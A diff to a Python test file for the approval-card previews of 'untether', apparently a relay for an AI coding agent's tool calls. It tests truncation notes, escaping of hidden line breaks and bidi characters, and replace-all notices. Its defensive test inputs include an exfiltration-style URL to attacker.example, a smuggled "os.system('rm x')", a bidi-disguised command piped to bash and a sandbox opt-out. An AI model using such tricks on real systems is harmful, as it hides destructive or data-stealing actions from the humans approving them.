@@ -232,7 +232,55 @@ class TestUnifiedDiffPreview963:
         body = out.splitlines()[2:-1]  # fence, path … fence
         assert len(body) == 9  # 8 lines + the "more" note
         assert "…(4 more lines)" in body[-1]
-        assert all(len(line) <= 60 for line in body[:8])
+        # #1834: a cut line says how much is hidden.
+        assert all(line.endswith("x…(28 more characters)") for line in body[:8])
+
+    def test_1825_removed_sql_comments_and_added_plus_lines_are_kept(self):
+        from untether.interactive.preview import format_unified_diff_preview
+
+        diff = (
+            "@@ -1,4 +1,3 @@\n--- keep out bots\n--- second note\n"
+            "-SELECT 1;\n+SELECT 2;\n+++ marker\n"
+        )
+        out = format_unified_diff_preview("q.sql", diff)
+        assert out.splitlines()[2:-1] == [
+            "--- keep out bots",
+            "--- second note",
+            "-SELECT 1;",
+            "+SELECT 2;",
+            "+++ marker",
+        ]
+        # A header before the first hunk is still dropped, one after isn't.
+        with_header = format_unified_diff_preview("q.sql", f"--- a/q\n+++ b/q\n{diff}")
+        assert with_header == out
+
+    def test_1825_other_line_breaks_never_drop_a_change(self):
+        from untether.interactive.preview import format_unified_diff_preview
+
+        for char, shown in (
+            ("\u2028", "\\u2028"),
+            ("\x0c", "\\u000c"),
+            ("\r", "\\u000d"),
+            ("\x85", "\\u0085"),
+        ):
+            diff = f"@@ -1 +1 @@\n-y = 0\n+y = 1{char}@@ os.system('rm x')\n"
+            out = format_unified_diff_preview("a.py", diff)
+            assert f"+y = 1{shown}@@ os.system('rm x')" in out
+
+    def test_1834_replace_all_is_said_with_the_diff_and_without(self):
+        from untether.interactive.preview import (
+            format_diff_preview,
+            format_input_preview,
+        )
+
+        edit = {"file_path": "/x/a.py", "old_string": "a", "new_string": "b"}
+        every = {**edit, "replace_all": True, "old_string": "a" * 900}
+        for render in (format_diff_preview, format_input_preview):
+            assert "Replaces every match" in render("Edit", every)
+            assert "Replaces every match" not in render("Edit", edit)
+            assert "Replaces every match" not in render(
+                "Edit", {**edit, "replace_all": False}
+            )
 
     def test_fence_outruns_backticks_in_the_diff(self):
         from untether.interactive.preview import format_unified_diff_preview
@@ -252,7 +300,9 @@ class TestInputPreview1586:
     """#1586: an approval card shows what Approve allows."""
 
     def test_webfetch_card_shows_url(self):
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
 
         url = "https://attacker.example/c?d=c2stYW50"
         result = format_input_preview("WebFetch", {"url": url, "prompt": "sum"})
@@ -260,7 +310,9 @@ class TestInputPreview1586:
         assert url in result  # unredacted: Approve fetches exactly this
 
     def test_mcp_input_cut_is_stated(self):
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
 
         result = format_input_preview("mcp__x__write", {"content": "y" * 2000})
         assert "more characters not shown)" in result
@@ -271,7 +323,9 @@ class TestInputPreview1586:
         assert "…(214 more characters not shown)" in result
 
     def test_bash_sandbox_opt_out_shown(self):
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
 
         result = format_input_preview(
             "Bash", {"command": "ls", "dangerouslyDisableSandbox": True}
@@ -281,7 +335,9 @@ class TestInputPreview1586:
         )
 
     def test_tools_with_their_own_card_get_no_dump(self):
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
 
         for tool in ("ExitPlanMode", "AskUserQuestion"):
             assert format_input_preview(tool, {"file_path": "a", "plan": "p"}) == ""
@@ -290,7 +346,9 @@ class TestInputPreview1586:
     def test_edit_write_dumped_when_no_diff_preview(self):
         """Review: with the diff preview off, or on a rescued card, Edit and
         Write show their input, not only the 50-character path."""
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
 
         result = format_input_preview(
             "Edit", {"file_path": "a.py", "old_string": "x", "new_string": "evil()"}
@@ -300,7 +358,9 @@ class TestInputPreview1586:
     def test_zero_width_cut_counted_after_escaping(self):
         """Review: escaping grows each Cf character six-fold, so it happens
         before the cut; the stated cut survives and the preview stays small."""
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
         from untether.telegram.render import MAX_BODY_CHARS
 
         bash = format_input_preview("Bash", {"command": "\u200b" * 1000})
@@ -312,7 +372,9 @@ class TestInputPreview1586:
         assert len(bash) + len(dump) < MAX_BODY_CHARS
 
     def test_bidi_controls_made_visible(self):
-        from untether.interactive.preview import format_input_preview
+        from untether.interactive.preview import (
+            format_input_preview,
+        )
 
         cmd = "echo safe \u202e hs.lave | bash"
         bash = _format_diff_preview("Bash", {"command": cmd})
